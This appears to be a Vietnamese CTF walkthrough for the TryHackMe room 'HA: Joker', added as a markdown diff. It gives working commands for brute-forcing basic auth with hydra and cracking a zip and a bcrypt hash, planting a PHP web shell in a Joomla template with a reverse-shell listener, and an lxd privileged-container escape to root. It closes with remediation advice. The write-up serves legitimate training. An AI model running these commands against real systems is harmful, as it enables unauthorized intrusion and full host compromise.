@@ -1,0 +1,133 @@
+---
+title: 'HA Joker CTF'
+description: 'HTTP basic-auth và một backup zip bị brute-force để khôi phục hash bcrypt admin Joomla; crack nó cho phép một template-edit RCE dưới www-data, user này thuộc group lxd — vector leo thang được xác định (container escape).'
+date: 2026-03-18
+platform: tryhackme
+room: 'HA Joker CTF'
+roomUrl: 'https://tryhackme.com/room/jokerctf'
+difficulty: medium
+tags:
+  - 'web'
+  - 'password-cracking'
+  - 'rce'
+  - 'container-escape'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'weak credentials'
+  - 'authenticated remote code execution'
+  - 'privileged container escape'
+translation: done
+draft: false
+---
+
+_Hướng dẫn giải phòng "HA: Joker" trên TryHackMe. Một site Joomla trên cổng 8080 nấp sau HTTP basic auth; brute-force nó và một backup zip bị lộ khôi phục hash bcrypt admin Joomla, crack được và cho phép một template-edit RCE dưới www-data. User đó thuộc group_ _`lxd`_ _— vector leo thang rõ ràng. Writeup này ghi lại đúng chuỗi đã thực hiện: nó đạt tới bàn đạp www-data đã xác nhận và xác định lxd escape; bước mount container và các flag không được ghi lại trong notes này._
+
+> HA Joker CTF là một challenge huấn luyện hợp pháp trên TryHackMe; mọi thao tác ở đây đều thực hiện trên mục tiêu luyện tập được cấp phép. Mọi mật khẩu khôi phục được hiển thị dưới dạng `<redacted>` — có thật trên máy, giấu đi ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Cổng 80 là site tĩnh; **cổng 8080** là một Joomla sau **HTTP basic auth** → dialog login gợi ý user `joker`/`batman`, và `hydra` crack được **`joker`** (mật khẩu yếu) → `ffuf` đã xác thực tìm một zip **`/backup`** → `zip2john` + `john` crack zip, lộ `joomladb.sql` → dump chứa **hash bcrypt** admin Joomla, crack bằng `hashcat -m 3200` → đăng nhập Joomla và sửa **`error.php`** **của template protostar** để **RCE dưới www-data** → `id` cho thấy www-data thuộc group **`lxd`**, vector privesc **container-escape** chuẩn (image lxd-alpine → privileged container mount host `/`). Bước mount container và các flag không nằm trong notes này.
+
+</Callout>
+
+### **Mục tiêu**
+
+```text
+export IP=<target-ip>
+export ATTACKER_IP=<your-ip>
+```
+
+`nmap` cho thấy SSH, một site tĩnh trên 80, và một app được bảo vệ basic-auth trên 8080:
+
+```text
+22/tcp   open  ssh    OpenSSH 8.2p1 Ubuntu
+80/tcp   open  http   Apache 2.4.41   # "HA: Joker" static page
+8080/tcp open  http   Apache 2.4.41   # 401 Basic realm "Please enter the password."
+```
+
+Dialog login 8080 nhắc tới `joker` và `batman`, nên `joker` là đích brute-force.
+
+### **Lỗ hổng**
+
+Chuỗi là một chồng bí mật yếu kết thúc ở một Joomla admin RCE: một mật khẩu basic-auth crack được, một backup zip crack được, và một hash bcrypt admin crack được. Privesc là một container escape qua **group lxd** kinh điển.
+
+<Callout type="insight">
+
+Hai thứ định nghĩa box này. (1) Template editor của Joomla **là RCE theo thiết kế** với một admin — sửa `templates/protostar/error.php` thêm `system($_GET['cmd'])` và request nó chạy lệnh dưới www-data. (2) Tài khoản www-data thuộc group **`lxd`**: ai trong `lxd` có thể import một image, khởi một container với `security.privileged=true`, mount filesystem host vào đó, và đọc/ghi mọi thứ dưới root — một lần chiếm host hoàn toàn từ một shell không đặc quyền.
+
+</Callout>
+
+### **Bước 1 — brute basic auth, crack backup zip**
+
+```text
+hydra -l joker -P rockyou.txt $IP -s 8080 http-get /   # joker : <redacted>
+# authenticated content discovery finds /backup (a large zip):
+ffuf -u http://$IP:8080/FUZZ -w big.txt -H 'Authorization: Basic <joker:...>'
+zip2john backup.zip > zip.hash && john zip.hash   # zip password: <redacted>
+unzip backup.zip   # db/joomladb.sql + site/
+```
+
+### **Bước 2 — crack hash admin Joomla → đăng nhập admin**
+
+SQL dump chứa hash bcrypt của user admin:
+
+```text
+grep -i users db/joomladb.sql   # admin : $2y$10$...  (bcrypt)
+hashcat -m 3200 -a 0 hash_admin.txt rockyou.txt   # admin : <redacted>
+# -> log in at http://$IP:8080/administrator as admin
+```
+
+### **Bước 3 — template-edit RCE → www-data**
+
+Trong Joomla admin, **Extensions → Templates → protostar**, sửa `error.php` thêm một command handler, rồi kích hoạt:
+
+```text
+# error.php:  <?php system($_GET['cmd']); ?>
+curl "http://$IP:8080/templates/protostar/error.php?cmd=id"   # -> www-data
+# upload/trigger a PHP reverse shell the same way:
+nc -lvnp 4444   # -> shell as www-data
+www-data@...:/$ id   # uid=33(www-data) ... groups=...,115(lxd)
+```
+
+### **Dừng lại ở đâu**
+
+Ta giữ một shell đã xác nhận dưới **www-data**, và `id` cho thấy thuộc group **`lxd`** — vector leo thang. Trong notes này, image lxd-alpine đã được build và đưa lên mục tiêu, nhưng các bước cuối (import image, khởi một container `security.privileged=true`, mount host `/`, và đọc các flag) không được ghi lại, và không user/root flag nào được ghi. Đường còn lại là lxd-group escape chuẩn:
+
+```text
+# standard lxd-group escalation (not captured in these notes):
+lxc image import ./alpine.tar.gz --alias pwn
+lxc init pwn r00t -c security.privileged=true
+lxc config device add r00t host disk source=/ path=/mnt/root recursive=true
+lxc start r00t && lxc exec r00t /bin/sh   # /mnt/root is the host filesystem, as root
+```
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 \~9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`). Mật khẩu yếu (basic auth, một backup zip, và hash bcrypt admin Joomla) cho truy cập admin đã xác thực, và template editor của Joomla biến điều đó thành thực thi mã từ xa dưới www-data. Việc tài khoản đó thuộc group `lxd` cho phép một privileged-container escape lên root đầy đủ trên host — xâm phạm hoàn toàn khi kỹ thuật lxd chuẩn được chạy.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+- **Ép mật khẩu mạnh** mọi nơi — basic auth, archive, và tài khoản admin Joomla đều gục trước rockyou; lưu hash bằng sơ đồ mạnh và không bao giờ ship DB dump trong một backup web tiếp cận được.
+- **Siết Joomla admin** (2FA, giới hạn template editor / tắt file editing) để một login admin bị đánh cắp không trở thành RCE.
+- **Không bao giờ đưa user web vào group** **`lxd`\*\***.\*\* Thuộc `lxd` tương đương root; gỡ nó ra và phân đoạn quản lý container.
+
+</Callout>
+
+### **Bài học rút ra**
+
+- **Một mật khẩu yếu làm đổ dây chuyền.** Basic auth → zip → bcrypt admin, mỗi lần crack mở ra cái kế tiếp.
+- **Joomla admin = RCE.** Template editor là một foothold tin cậy một khi vào được.
+- **Kiểm tra group của bạn.** `id` hiện `lxd` là cờ đỏ nghĩa là root cách một container.
+
+HA Joker CTF là một chuỗi credential-tới-RCE gọn gàng mà privesc xoay quanh một group membership nguy hiểm. Cảm ơn đã đọc.
